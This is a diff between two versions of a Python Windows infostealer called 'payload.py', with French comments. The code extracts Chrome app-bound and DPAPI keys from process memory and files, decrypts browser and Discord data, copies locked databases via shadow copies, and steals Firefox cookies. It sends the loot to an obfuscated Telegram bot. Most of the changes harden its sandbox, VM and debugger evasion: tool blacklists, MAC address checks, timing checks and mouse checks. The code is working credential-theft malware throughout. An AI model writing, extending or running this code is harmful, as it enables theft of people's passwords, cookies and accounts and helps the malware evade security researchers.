@@ -1,4 +1,4 @@
-# payload.py — v11
+# payload.py — v12
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, random, wave
 from ctypes import wintypes
@@ -6,28 +6,23 @@ from pathlib import Path
 from datetime import datetime
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
-# ── deps auto-install ─────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# DEPS AUTO-INSTALL
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _install_deps():
     import importlib
     PACKAGES = {
-        "win32crypt":  "pywin32",
-        "win32cred":   "pywin32",
-        "Crypto":      "pycryptodome",
-        "mss":         "mss",
-        "keyboard":    "keyboard",
-        "psutil":      "psutil",
-        "PIL":         "Pillow",
-        "pyaudio":     "pyaudio",
-        "requests":    "requests",
-        "cv2":         "opencv-python",
+        "win32crypt": "pywin32", "win32cred": "pywin32",
+        "Crypto":     "pycryptodome", "mss": "mss",
+        "keyboard":   "keyboard",     "psutil": "psutil",
+        "PIL":        "Pillow",       "pyaudio": "pyaudio",
+        "requests":   "requests",     "cv2": "opencv-python",
     }
     missing = []
     for mod, pkg in PACKAGES.items():
-        try:
-            importlib.import_module(mod)
-        except ImportError:
-            missing.append(pkg)
+        try: importlib.import_module(mod)
+        except ImportError: missing.append(pkg)
     for pkg in dict.fromkeys(missing):
         try:
             subprocess.run(
@@ -37,62 +32,32 @@ def _install_deps():
         except Exception:
             pass
 
-# ── crypto ────────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# CRYPTO
+# ══════════════════════════════════════════════════════════════════════════════
 
 def xor(data: bytes, key: bytes) -> bytes:
     return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
 
 def rc4(key: bytes, data: bytes) -> bytes:
     try:
-        ARC4 = _import("Crypto.Cipher.ARC4").ARC4
-        c = ARC4.new(key)
-        return c.encrypt(data)
+        from Crypto.Cipher import ARC4
+        return ARC4.new(key).encrypt(data)
     except Exception:
         pass
-    S = list(range(256))
-    j = 0
+    S = list(range(256)); j = 0
     for i in range(256):
         j = (j + S[i] + key[i % len(key)]) % 256
         S[i], S[j] = S[j], S[i]
-    i = j = 0
-    out = []
+    i = j = 0; out = []
     for b in data:
-        i = (i + 1) % 256
-        j = (j + S[i]) % 256
+        i = (i + 1) % 256; j = (j + S[i]) % 256
         S[i], S[j] = S[j], S[i]
         out.append(b ^ S[(S[i] + S[j]) % 256])
     return bytes(out)
 
-def _derive_key() -> bytes:
-    """Dérive la clé depuis des artifacts machine pour lier le binaire."""
-    parts = []
-    try:
-        import winreg
-        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
-                           r"SOFTWARE\Microsoft\Cryptography")
-        guid, _ = winreg.QueryValueEx(k, "MachineGuid")
-        winreg.CloseKey(k)
-        parts.append(guid.encode())
-    except Exception:
-        pass
-    try:
-        vol_serial = ctypes.c_ulong(0)
-        ctypes.windll.kernel32.GetVolumeInformationW(
-            "C:\\", None, 0, ctypes.byref(vol_serial), None, None, None, 0
-        )
-        parts.append(str(vol_serial.value).encode())
-    except Exception:
-        pass
-    try:
-        parts.append(os.getenv("COMPUTERNAME", "").encode())
-        parts.append(os.getenv("USERNAME", "").encode())
-    except Exception:
-        pass
-    if not parts:
-        parts = [b"ci-build-fallback"]
-    combined = b"|".join(parts)
-    return hashlib.sha256(combined).digest()[:16]
-
+# ── REMPLACER CES VALEURS PAR TES PROPRES BLOBS ───────────────────────────────
+# Pour générer : rc4(sha256(b"ci-build-key")[:16], b"TON_BOT_TOKEN").hex()
 _KEY         = hashlib.sha256(b"ci-build-key").digest()[:16]
 _ENC_TOKEN   = bytes.fromhex("99414854785526714d10af4feb5b58a15d73095d642f5d8dba43b9ec1a7488aad0f840819a5306abd881312f0043")
 _ENC_CHAT_ID = bytes.fromhex("9841455772512a724611")
@@ -100,13 +65,9 @@ _ENC_CHAT_ID = bytes.fromhex("9841455772512a724611")
 def _token()   -> str: return rc4(_KEY, _ENC_TOKEN).decode()
 def _chat_id() -> str: return rc4(_KEY, _ENC_CHAT_ID).decode()
 
-# ── helpers ───────────────────────────────────────────────────────────────────
-
-def _import(name):
-    import importlib
-    return importlib.import_module(name)
-
-# ── win32 structs ─────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# WIN32 STRUCTS & HELPERS
+# ══════════════════════════════════════════════════════════════════════════════
 
 class PROCESSENTRY32(ctypes.Structure):
     _fields_ = [
@@ -157,7 +118,9 @@ PAGE_READABLE      = {0x02, 0x04, 0x20, 0x40}
 k32  = ctypes.WinDLL("kernel32", use_last_error=True)
 ntdl = ctypes.WinDLL("ntdll",    use_last_error=True)
 
-# ── process helpers ───────────────────────────────────────────────────────────
+def _import(name):
+    import importlib
+    return importlib.import_module(name)
 
 def _pids_by_name(name: str) -> list:
     snap = k32.CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0)
@@ -180,29 +143,24 @@ def _rpm(handle, addr: int, size: int) -> bytes:
     return bytes(buf[:read.value]) if ok else b""
 
 def _readable_regions(handle):
-    si   = SYSTEM_INFO()
+    si  = SYSTEM_INFO()
     k32.GetSystemInfo(ctypes.byref(si))
-    mbi  = MEMORY_BASIC_INFORMATION()
+    mbi = MEMORY_BASIC_INFORMATION()
     addr = si.lpMinimumApplicationAddress or 0x10000
     end  = si.lpMaximumApplicationAddress or 0x7FFFFFFFFFFF
     while addr < end:
-        ret = k32.VirtualQueryEx(
-            handle, ctypes.c_void_p(addr),
-            ctypes.byref(mbi), ctypes.sizeof(mbi),
-        )
+        ret = k32.VirtualQueryEx(handle, ctypes.c_void_p(addr), ctypes.byref(mbi), ctypes.sizeof(mbi))
         if not ret:
-            addr += 0x1000
-            continue
-        if (mbi.State == MEM_COMMIT
-                and mbi.Protect in PAGE_READABLE
-                and mbi.RegionSize > 0):
+            addr += 0x1000; continue
+        if mbi.State == MEM_COMMIT and mbi.Protect in PAGE_READABLE and mbi.RegionSize > 0:
             yield mbi.BaseAddress, mbi.RegionSize
         next_addr = (mbi.BaseAddress or addr) + (mbi.RegionSize or 0x1000)
-        if next_addr <= addr:
-            break
+        if next_addr <= addr: break
         addr = next_addr
 
-# ── ABE key (Chrome 127+) ─────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# APP-BOUND ENCRYPTION (Chrome 127+)
+# ══════════════════════════════════════════════════════════════════════════════
 
 _ABE_MAGICS = [b"APPBOUND", b"AppBound", b"appbound"]
 _CHUNK      = 0x20000
@@ -210,47 +168,35 @@ _CHUNK      = 0x20000
 def _scan_app_bound_key(pid: int):
     flags  = PROCESS_VM_READ | PROCESS_QUERY_INFO
     handle = k32.OpenProcess(flags, False, pid)
-    if not handle:
-        return None
+    if not handle: return None
     try:
         for base, size in _readable_regions(handle):
-            offset    = 0
-            remaining = size
+            offset = 0; remaining = size
             while remaining > 0:
                 chunk = min(_CHUNK, remaining)
                 blob  = _rpm(handle, base + offset, chunk)
-                if not blob:
-                    break
+                if not blob: break
                 for magic in _ABE_MAGICS:
                     pos = 0
                     while True:
                         pos = blob.find(magic, pos)
-                        if pos == -1:
-                            break
+                        if pos == -1: break
                         key_addr  = base + offset + pos + len(magic)
                         key_bytes = _rpm(handle, key_addr, 32)
                         if len(key_bytes) == 32 and len(set(key_bytes)) > 8:
                             return key_bytes
                         pos += 1
-                offset    += chunk
-                remaining -= chunk
+                offset += chunk; remaining -= chunk
     finally:
         k32.CloseHandle(handle)
     return None
 
 def _extract_app_bound_key_pipe():
-    """Tente d'extraire la clé ABE via le Named Pipe ChromeAppBound."""
     try:
         PIPE = r"\\.\pipe\ChromeAppBound"
-        h = k32.CreateFileW(
-            PIPE,
-            0xC0000000,  # GENERIC_READ | GENERIC_WRITE
-            0, None, 3,  # OPEN_EXISTING
-            0, None,
-        )
+        h = k32.CreateFileW(PIPE, 0xC0000000, 0, None, 3, 0, None)
         if h and h != ctypes.c_void_p(-1).value:
-            buf  = (ctypes.c_char * 64)()
-            read = ctypes.c_ulong(0)
+            buf = (ctypes.c_char * 64)(); read = ctypes.c_ulong(0)
             k32.ReadFile(h, buf, 64, ctypes.byref(read), None)
             k32.CloseHandle(h)
             if read.value == 32:
@@ -261,13 +207,10 @@ def _extract_app_bound_key_pipe():
 
 def _extract_app_bound_key():
     k = _extract_app_bound_key_pipe()
-    if k:
-        return k
+    if k: return k
     for pid in _pids_by_name("chrome.exe"):
         k = _scan_app_bound_key(pid)
-        if k:
-            return k
-    # Lancer Chrome headless et rescanner
+        if k: return k
     try:
         la  = os.getenv("LOCALAPPDATA", "")
         exe = Path(la) / "Google/Chrome/Application/chrome.exe"
@@ -276,35 +219,31 @@ def _extract_app_bound_key():
                 [str(exe), "--headless", "--disable-gpu", "about:blank"],
                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
             )
-            time.sleep(1.5)
+            time.sleep(2)
             for pid in _pids_by_name("chrome.exe"):
                 k = _scan_app_bound_key(pid)
-                if k:
-                    p.terminate()
-                    return k
+                if k: p.terminate(); return k
             p.terminate()
     except Exception:
         pass
     return None
 
-# ── browser key ───────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# BROWSER KEY / AES-GCM
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _browser_key(base: Path, browser: str = ""):
     if browser.lower() == "chrome":
         ab = _extract_app_bound_key()
-        if ab:
-            return ab
+        if ab: return ab
     try:
         import win32crypt
         ls = base / "Local State"
-        if not ls.exists():
-            return None
-        with open(ls, encoding="utf-8") as f:
-            data = json.load(f)
-        enc = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-        key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-        if key and len(key) >= 16:
-            return key
+        if not ls.exists(): return None
+        data = json.loads(ls.read_text(encoding="utf-8"))
+        enc  = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
+        key  = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+        if key and len(key) >= 16: return key
     except Exception:
         pass
     try:
@@ -316,19 +255,15 @@ def _browser_key(base: Path, browser: str = ""):
             if m:
                 enc = base64.b64decode(m.group(1))[5:]
                 key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-                if key and len(key) >= 16:
-                    return key
+                if key and len(key) >= 16: return key
     except Exception:
         pass
     return None
 
-# ── AES-GCM ───────────────────────────────────────────────────────────────────
-
 def _aes_decrypt(buff: bytes, key: bytes) -> str:
-    if not buff or not key:
-        return ""
+    if not buff or not key: return ""
     try:
-        AES = _import("Crypto.Cipher.AES").AES
+        from Crypto.Cipher import AES
     except Exception:
         return ""
     attempts = []
@@ -336,13 +271,11 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
         attempts += [(3, 15)]
     attempts += [(0, 12), (3, 12), (3, 15), (0, 15)]
     for nonce_off, ct_off in attempts:
-        if len(buff) < ct_off + 16:
-            continue
+        if len(buff) < ct_off + 16: continue
         try:
             nonce  = buff[nonce_off:nonce_off + 12]
             ct_tag = buff[ct_off:]
-            if len(ct_tag) < 16:
-                continue
+            if len(ct_tag) < 16: continue
             cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
             pt     = cipher.decrypt(ct_tag[:-16])
             result = pt.decode("utf-8", errors="replace").strip("\x00")
@@ -358,34 +291,31 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
     return ""
 
 def _discord_aes_decrypt(payload: bytes, key: bytes) -> str:
-    if not payload or len(payload) < 15 or not key:
-        return ""
+    if not payload or len(payload) < 15 or not key: return ""
     try:
-        AES = _import("Crypto.Cipher.AES").AES
+        from Crypto.Cipher import AES
     except Exception:
         return ""
     for nonce_off, verify in [(3, True), (3, False), (0, True), (0, False)]:
         try:
             nonce  = payload[nonce_off:nonce_off + 12]
             ct_tag = payload[nonce_off + 12:]
-            if len(ct_tag) < 17:
-                continue
+            if len(ct_tag) < 17: continue
             cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
             pt = cipher.decrypt_and_verify(ct_tag[:-16], ct_tag[-16:]) if verify \
                  else cipher.decrypt(ct_tag[:-16])
             result = pt.decode("utf-8", errors="replace").strip()
-            if result and len(result) > 20:
-                return result
+            if result and len(result) > 20: return result
         except Exception:
             continue
     return ""
 
-# ── tmp copy (VSS fallback) ───────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# DB / FILE HELPERS
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _vss_copy(src: Path) -> Path | None:
-    """Shadow copy via WMI pour les DBs verrouillées par Chrome."""
     try:
-        import tempfile
         ps_script = (
             "$s=(Get-WmiObject -List Win32_ShadowCopy).Create('C:\\\\','ClientAccessible');"
             "$id=$s.ShadowID;"
@@ -399,8 +329,7 @@ def _vss_copy(src: Path) -> Path | None:
             timeout=20, stderr=subprocess.DEVNULL, text=True,
         ).strip()
         p = Path(out)
-        if p.exists():
-            return p
+        if p.exists(): return p
     except Exception:
         pass
     return None
@@ -419,8 +348,7 @@ def _tmp_copy(src: Path) -> Path:
             return dst
         except PermissionError:
             vss = _vss_copy(src)
-            if vss:
-                return vss
+            if vss: return vss
             time.sleep(0.4)
         except Exception:
             time.sleep(0.2)
@@ -432,7 +360,20 @@ def _tmp_cleanup(dst: Path):
         try: p.unlink(missing_ok=True)
         except: pass
 
-# ── anti-analyse ──────────────────────────────────────────────────────────────
+def _open_db(path: Path):
+    import sqlite3
+    for uri in (f"file:{path}?immutable=1", f"file:{path}?mode=ro", str(path)):
+        try:
+            conn = sqlite3.connect(uri, uri=uri.startswith("file:"), timeout=3)
+            conn.execute("PRAGMA wal_checkpoint(PASSIVE)")
+            return conn
+        except Exception:
+            continue
+    return None
+
+# ══════════════════════════════════════════════════════════════════════════════
+# ANTI-ANALYSE — VERSION RENFORCÉE
+# ══════════════════════════════════════════════════════════════════════════════
 
 _BLACKLIST = {
     "wireshark","procmon","procexp","x64dbg","ollydbg","ida","ida64",
@@ -441,6 +382,7 @@ _BLACKLIST = {
     "regmon","filemon","tcpview","autoruns","processhacker","dnspy",
     "dotpeek","ilspy","de4dot","megadumper","scyllaHide","hollows_hunter",
     "any.run","hybrid-analysis","cape","drrun","apimonitor","frida",
+    "hashcat","immunity debugger","lordpe","protection_id","reko",
 }
 
 _VM_REGISTRY_KEYS = [
@@ -450,156 +392,181 @@ _VM_REGISTRY_KEYS = [
     (r"SYSTEM\CurrentControlSet\Services\vmci",         "HKLM"),
     (r"SYSTEM\CurrentControlSet\Services\vmhgfs",       "HKLM"),
     (r"HARDWARE\DEVICEMAP\Scsi\Scsi Port 0\Scsi Bus 0\Target Id 0\Logical Unit Id 0", "HKLM"),
+    (r"SOFTWARE\Microsoft\Virtual Machine\Guest\Parameters", "HKLM"),
+    (r"SOFTWARE\Parallels\Tools",                       "HKLM"),
 ]
 
 def _check_vm_registry() -> bool:
     import winreg
-    for sub, hive_name in _VM_REGISTRY_KEYS:
-        hive = winreg.HKEY_LOCAL_MACHINE
+    for sub, _ in _VM_REGISTRY_KEYS:
         try:
-            k = winreg.OpenKey(hive, sub)
+            k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, sub)
             winreg.CloseKey(k)
             return True
         except Exception:
             pass
     return False
 
-def _check_cpuid_hypervisor() -> bool:
-    """Vérifie le bit hypervisor via CPUID leaf 1 ECX bit 31."""
+def _check_vm_artifacts() -> bool:
+    """Vérifie la présence de fichiers/services/MACs typiques de VM."""
+    vm_files = [
+        r"C:\Windows\System32\drivers\vmhgfs.sys",
+        r"C:\Windows\System32\drivers\VBoxMouse.sys",
+        r"C:\Windows\System32\drivers\VBoxGuest.sys",
+        r"C:\Windows\System32\vboxdisp.dll",
+        r"C:\Program Files\VMware\VMware Tools\vmtoolsd.exe",
+        r"C:\Program Files\Oracle\VirtualBox Guest Additions\VBoxService.exe",
+    ]
+    for f in vm_files:
+        if Path(f).exists(): return True
+    # MAC OUI check
     try:
-        # Exécuter via un appel inline assembleur x64 est complexe en Python pur ;
-        # on utilise une alternative : lire le registry CPUID via WMI
+        out = subprocess.check_output(
+            ["getmac", "/fo", "csv", "/nh"], text=True, stderr=subprocess.DEVNULL, timeout=5
+        )
+        vm_ouis = {"00:0C:29", "00:50:56", "08:00:27", "00:1C:14", "00:05:69"}
+        for line in out.splitlines():
+            mac = line.split(",")[0].strip().strip('"').replace("-", ":").upper()
+            if any(mac.startswith(oui.upper()) for oui in vm_ouis):
+                return True
+    except Exception:
+        pass
+    return False
+
+def _check_cpuid_hypervisor() -> bool:
+    try:
         out = subprocess.check_output(
             ["powershell", "-NoProfile", "-NonInteractive", "-Command",
              "(Get-WmiObject -Class Win32_Processor).VirtualizationFirmwareEnabled"],
             timeout=5, stderr=subprocess.DEVNULL, text=True,
         ).strip().lower()
-        if out == "true":
-            return True
+        if out == "true": return True
     except Exception:
         pass
-    # Fallback: vérifier presence de drivers hyperviseur connus
-    vm_drivers = ["vmmouse", "vmusbmouse", "vmrawdsk", "vmaudio", "vmxnet",
-                  "vmscsi", "vmx_svga", "prl_pv32", "prl_paravirt_usb"]
+    vm_drivers = ["vmmouse","vmusbmouse","vmrawdsk","vmaudio","vmxnet",
+                  "vmscsi","vmx_svga","prl_pv32","prl_paravirt_usb","vgasave"]
     try:
         import winreg
-        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
-                           r"SYSTEM\CurrentControlSet\Services")
+        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Services")
         i = 0
         while True:
             try:
                 name = winreg.EnumKey(k, i).lower()
-                if any(d in name for d in vm_drivers):
-                    return True
+                if any(d in name for d in vm_drivers): return True
                 i += 1
-            except OSError:
-                break
+            except OSError: break
         winreg.CloseKey(k)
     except Exception:
         pass
     return False
 
 def _check_rdtsc_timing() -> bool:
-    """Détecte les sandboxes par timing anormal (exécution trop rapide ou trop lente)."""
     try:
-        import time as _time
-        t0 = _time.perf_counter_ns()
-        # Opération qui prend un temps mesurable sur vrai hardware
-        x = 0
+        t0 = time.perf_counter_ns()
+        x  = 0
         for _ in range(1_000_000):
             x ^= random.randint(0, 0xFFFF)
-        t1 = _time.perf_counter_ns()
-        elapsed_ms = (t1 - t0) / 1_000_000
-        # < 5ms ou > 5000ms = suspect
-        if elapsed_ms < 5 or elapsed_ms > 5000:
-            return True
+        elapsed_ms = (time.perf_counter_ns() - t0) / 1_000_000
+        if elapsed_ms < 5 or elapsed_ms > 8000: return True
     except Exception:
         pass
     return False
 
+def _check_username_hostname() -> bool:
+    """Noms génériques souvent utilisés par les sandboxes."""
+    generic = {
+        "sandbox","virus","malware","test","sample","admin","user",
+        "john","peter","alice","bob","george","mike","julia",
+        "analysis","av","cuckoo","anyrun","vmuser","vboxuser",
+    }
+    hostname = socket.gethostname().lower()
+    username = os.getenv("USERNAME","").lower()
+    if any(g in hostname for g in generic): return True
+    if any(g in username for g in generic): return True
+    return False
+
 def _check_sandbox() -> bool:
+    # Uptime < 3min
     gtc = ctypes.windll.kernel32.GetTickCount64
-    if gtc and gtc() < 3 * 60 * 1000:
-        return True
-    if _check_vm_registry():
-        return True
-    if _check_cpuid_hypervisor():
-        return True
-    if _check_rdtsc_timing():
-        return True
+    if gtc and gtc() < 3 * 60 * 1000: return True
+    # VM / Hyperviseur
+    if _check_vm_registry():    return True
+    if _check_vm_artifacts():   return True
+    if _check_cpuid_hypervisor(): return True
+    if _check_rdtsc_timing():   return True
+    if _check_username_hostname(): return True
+    # Ressources insuffisantes
     try:
         psutil = _import("psutil")
-        if len(psutil.pids()) < 30:
-            return True
-        if psutil.virtual_memory().total < 1 * 1024 ** 3:
-            return True
-        if psutil.cpu_count(logical=True) < 1:
-            return True
-        if psutil.disk_usage("/").total < 30 * 1024 ** 3:
-            return True
+        if len(psutil.pids()) < 30:                        return True
+        if psutil.virtual_memory().total < 2 * 1024 ** 3: return True
+        if psutil.cpu_count(logical=True) < 2:             return True
+        if psutil.disk_usage("/").total < 50 * 1024 ** 3: return True
     except Exception:
         pass
+    # Résolution d'écran
     u32 = ctypes.windll.user32
-    if u32.GetSystemMetrics(0) < 640 or u32.GetSystemMetrics(1) < 480:
-        return True
+    if u32.GetSystemMetrics(0) < 640 or u32.GetSystemMetrics(1) < 480: return True
+    # Debugger
     dbg = ctypes.windll.kernel32.IsDebuggerPresent
-    if dbg and dbg():
-        return True
+    if dbg and dbg(): return True
     rdbg = ctypes.windll.kernel32.CheckRemoteDebuggerPresent
     if rdbg:
         flag = ctypes.c_bool(False)
         rdbg(k32.GetCurrentProcess(), ctypes.byref(flag))
-        if flag.value:
-            return True
+        if flag.value: return True
+    # NtGlobalFlag
     try:
         pbi = (ctypes.c_ulong * 6)()
-        ntdl.NtQueryInformationProcess(
-            k32.GetCurrentProcess(), 0,
-            ctypes.byref(pbi), ctypes.sizeof(pbi), None,
-        )
+        ntdl.NtQueryInformationProcess(k32.GetCurrentProcess(), 0, ctypes.byref(pbi), ctypes.sizeof(pbi), None)
         peb_addr  = pbi[1]
         ngf_bytes = _rpm(k32.GetCurrentProcess(), peb_addr + 0x68, 4)
-        if ngf_bytes and struct.unpack_from("<I", ngf_bytes)[0] & 0x70:
-            return True
+        if ngf_bytes and struct.unpack_from("<I", ngf_bytes)[0] & 0x70: return True
     except Exception:
         pass
+    # Processus suspects
     try:
         psutil = _import("psutil")
         for p in psutil.process_iter(["name"]):
             n = (p.info.get("name") or "").lower()
-            if any(b in n for b in _BLACKLIST):
-                return True
+            if any(b in n for b in _BLACKLIST): return True
     except Exception:
         pass
-    # Check souris dans thread séparé pour ne pas bloquer
-    result = [False]
-    def _mouse_check():
-        class PT(ctypes.Structure):
-            _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
-        p1, p2 = PT(), PT()
-        u32.GetCursorPos(ctypes.byref(p1))
-        time.sleep(3)
-        u32.GetCursorPos(ctypes.byref(p2))
-        if abs(p1.x - p2.x) + abs(p1.y - p2.y) < 3:
-            result[0] = True
-    t = threading.Thread(target=_mouse_check, daemon=True)
-    t.start()
-    t.join(timeout=4)
-    if result[0]:
-        return True
+    # Souris statique — uniquement si présent (skip sur RDP/serveur sans input)
+    try:
+        psutil = _import("psutil")
+        # On ne fait le check souris que si une session interactive est détectée
+        if u32.GetSystemMetrics(19) > 0:  # SM_MOUSEPRESENT
+            result = [False]
+            class PT(ctypes.Structure):
+                _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
+            def _mouse_check():
+                p1, p2 = PT(), PT()
+                u32.GetCursorPos(ctypes.byref(p1))
+                time.sleep(3)
+                u32.GetCursorPos(ctypes.byref(p2))
+                if abs(p1.x - p2.x) + abs(p1.y - p2.y) < 3:
+                    result[0] = True
+            t = threading.Thread(target=_mouse_check, daemon=True)
+            t.start(); t.join(timeout=4)
+            if result[0]: return True
+    except Exception:
+        pass
     return False
 
 def _jitter(base=3, spread=2):
     time.sleep(base + random.uniform(0, spread))
 
-# ── session / bot ─────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# SESSION / BOT
+# ══════════════════════════════════════════════════════════════════════════════
 
 _UA_POOL = [
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6478.182 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 11.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36 Edg/127.0.2651.86",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36",
 ]
 
 _sess = None
@@ -614,15 +581,14 @@ def _session():
         _sess = req.Session()
         _sess.mount("https://", adapter)
         _sess.headers.update({
-            "User-Agent": random.choice(_UA_POOL),
-            "Connection":  "keep-alive",
+            "User-Agent":     random.choice(_UA_POOL),
+            "Connection":     "keep-alive",
             "Accept-Language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
         })
     return _sess
 
 def _rotate_ua():
-    if _sess:
-        _sess.headers.update({"User-Agent": random.choice(_UA_POOL)})
+    if _sess: _sess.headers.update({"User-Agent": random.choice(_UA_POOL)})
 
 def _bot_url(): return f"https://api.telegram.org/bot{_token()}"
 
@@ -632,8 +598,7 @@ def _post(endpoint: str, **kwargs):
         try:
             _rotate_ua()
             r = _session().post(url, timeout=25, **kwargs)
-            if r.ok:
-                return r
+            if r.ok: return r
             if r.status_code == 429:
                 retry_after = r.json().get("parameters", {}).get("retry_after", 5)
                 time.sleep(min(retry_after + random.uniform(0, 2), 30))
@@ -643,12 +608,9 @@ def _post(endpoint: str, **kwargs):
         time.sleep(2 ** attempt + random.random())
     return None
 
-# ── envoi fichiers > 50MB : split ─────────────────────────────────────────────
-
-_TG_MAX_BYTES = 48 * 1024 * 1024  # 48MB marge sécurité
+_TG_MAX_BYTES = 48 * 1024 * 1024
 
 def _send_file_chunked(path: Path, caption: str = "", chat=None):
-    """Split les fichiers dépassant la limite Telegram et envoie les parties."""
     chat = chat or _chat_id()
     size = path.stat().st_size
     if size <= _TG_MAX_BYTES:
@@ -659,18 +621,14 @@ def _send_file_chunked(path: Path, caption: str = "", chat=None):
     with open(path, "rb") as f:
         while True:
             chunk = f.read(_TG_MAX_BYTES)
-            if not chunk:
-                break
+            if not chunk: break
             part_path = Path(tempfile.mktemp(suffix=f".part{part}{path.suffix}"))
             part_path.write_bytes(chunk)
             send_file(part_path, caption=f"{caption} [part {part+1}]", chat=chat)
             part_path.unlink(missing_ok=True)
             part += 1
 
-# ── header machine ────────────────────────────────────────────────────────────
-
 _MACHINE_HEADER = None
-
 def _machine_header() -> str:
     global _MACHINE_HEADER
     if _MACHINE_HEADER is None:
@@ -686,8 +644,7 @@ def _machine_header() -> str:
 def send(text: str, chat=None, header: str = ""):
     chat = chat or _chat_id()
     body = f"{header}\n{text}" if header else text
-    _post("sendMessage",
-          json={"chat_id": chat, "text": body[:4096], "parse_mode": "Markdown"})
+    _post("sendMessage", json={"chat_id": chat, "text": body[:4096], "parse_mode": "Markdown"})
 
 def send_tagged(tag: str, text: str, chat=None):
     h = f"{_machine_header()}\n━━━━━━━━━━━━━━\n📦 *{tag}*"
@@ -702,8 +659,7 @@ def send_file(path: Path, caption: str = "", chat=None):
                 r = _post("sendDocument",
                           data={"chat_id": chat, "caption": cap, "parse_mode": "Markdown"},
                           files={"document": f})
-                if r:
-                    return
+                if r: return
         except Exception:
             pass
         time.sleep(2 ** attempt + random.random())
@@ -719,7 +675,9 @@ def send_photo(path: Path, caption: str = "", chat=None):
     except Exception:
         pass
 
-# ── browser paths / profiles ──────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# BROWSER PATHS / PROFILES
+# ══════════════════════════════════════════════════════════════════════════════
 
 _BROWSER_PATHS = {
     "Chrome":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Google/Chrome/User Data",
@@ -731,35 +689,31 @@ _BROWSER_PATHS = {
     "Yandex":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Yandex/YandexBrowser/User Data",
     "Thorium": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Thorium/User Data",
     "Arc":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Arc/User Data",
+    "Chromium":lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Chromium/User Data",
+    "Cốc Cốc": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CocCoc/Browser/User Data",
+    "Cent":    lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CentBrowser/User Data",
 }
 
 def _profiles(base: Path):
-    if base is None or not base.exists():
-        return
+    if base is None or not base.exists(): return
     seen = set()
-    for name in ["Default"] + [f"Profile {i}" for i in range(1, 25)] + ["Guest Profile"]:
+    candidates = (
+        ["Default"]
+        + [f"Profile {i}" for i in range(1, 50)]
+        + ["Guest Profile", "System Profile"]
+    )
+    for name in candidates:
         p = base / name
         if p.is_dir() and p not in seen:
-            seen.add(p)
-            yield p
+            seen.add(p); yield p
 
-def _open_db(path: Path):
-    import sqlite3
-    for uri in (f"file:{path}?immutable=1", f"file:{path}?mode=ro", str(path)):
-        try:
-            conn = sqlite3.connect(uri, uri=uri.startswith("file:"), timeout=3)
-            conn.execute("PRAGMA wal_checkpoint(PASSIVE)")
-            return conn
-        except Exception:
-            continue
-    return None
-
-# ── Firefox ───────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# FIREFOX
+# ══════════════════════════════════════════════════════════════════════════════
 
 def _firefox_profiles():
     base = Path(os.getenv("APPDATA", "")) / "Mozilla/Firefox/Profiles"
-    if not base.exists():
-        return []
+    if not base.exists(): return []
     return [p for p in base.iterdir() if p.is_dir()]
 
 def steal_firefox():
@@ -784,7 +738,7 @@ def steal_firefox():
             try:
                 conn = sqlite3.connect(str(tmp), timeout=3)
                 rows = conn.cursor().execute(
-                    "SELECT host, name, value, path, expiry, isSecure FROM moz_cookies LIMIT 2000"
+                    "SELECT host, name, value, path, expiry, isSecure FROM moz_cookies LIMIT 5000"
                 ).fetchall()
                 conn.close()
                 for host, name, value, path_, exp, secure in rows:
@@ -795,7 +749,9 @@ def steal_firefox():
